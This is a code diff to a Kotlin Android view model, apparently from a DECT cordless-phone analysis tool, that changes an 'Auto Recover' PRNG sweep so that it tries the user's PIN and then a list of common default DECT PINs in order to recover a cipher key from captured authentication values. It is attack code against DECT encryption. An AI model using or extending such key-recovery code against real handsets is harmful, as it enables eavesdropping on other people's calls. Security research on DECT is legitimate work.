@@ -1354,23 +1354,43 @@ class DeDectiveViewModel(application: Application) : AndroidViewModel(applicatio
                 }
             }
 
-            // 2. OpenMP vendor_A_PRNG sweep (if PIN/AC + auth fields present)
-            if (matchedCk.isEmpty() && hasAuth && s.recoveryPinOrAc.isNotBlank()) {
-                tried += "PRNG Sweep"
-                _uiState.update { it.copy(recoveryStatus = "Auto Recover [2/4]: vendor_A_PRNG sweep...") }
-                val res = withContext(Dispatchers.Default) {
-                    NativeCryptoAttack.nativePrngSweep(
-                        s.recoveryPinOrAc,
-                        s.recoveryRsAuthHex,
-                        s.recoveryRandFHex,
-                        s.recoveryRes1Hex
-                    )
+            // 2. OpenMP vendor_A_PRNG sweep (user PIN/AC first, then top DECT default PINs)
+            if (matchedCk.isEmpty() && hasAuth) {
+                val topDefaultPins = listOf(
+                    "0000", "1234", "1111", "9999", "0001",
+                    "2222", "3333", "4444", "5555", "6666",
+                    "7777", "8888", "2580", "0852", "1212", "4321"
+                )
+                val pinsToTry = buildList {
+                    val custom = s.recoveryPinOrAc.trim()
+                    if (custom.isNotEmpty()) add(custom)
+                    for (p in topDefaultPins) {
+                        if (p != custom) add(p)
+                    }
                 }
-                val ck = res?.substringAfter("CK:", "")?.takeIf { it.length == 16 } ?: ""
-                if (res != null && ck.isNotEmpty()) {
-                    matchedStatus = "Auto Recover: vendor_A_PRNG matched & key applied"
-                    matchedOutput = res
-                    matchedCk = ck
+                tried += "PRNG Sweep (${pinsToTry.size} top PINs)"
+                for ((idx, pin) in pinsToTry.withIndex()) {
+                    if (!isActive || matchedCk.isNotEmpty()) break
+                    _uiState.update {
+                        it.copy(
+                            recoveryStatus = "Auto Recover [2/4]: vendor_A_PRNG sweep (PIN $pin, ${idx + 1}/${pinsToTry.size})..."
+                        )
+                    }
+                    val res = withContext(Dispatchers.Default) {
+                        NativeCryptoAttack.nativePrngSweep(
+                            pin,
+                            s.recoveryRsAuthHex,
+                            s.recoveryRandFHex,
+                            s.recoveryRes1Hex
+                        )
+                    }
+                    val ck = res?.substringAfter("CK:", "")?.takeIf { it.length == 16 } ?: ""
+                    if (res != null && ck.isNotEmpty()) {
+                        matchedStatus = "Auto Recover: vendor_A_PRNG matched (PIN $pin) & key applied"
+                        matchedOutput = "PIN:$pin|$res"
+                        matchedCk = ck
+                        break
+                    }
                 }
             }
 
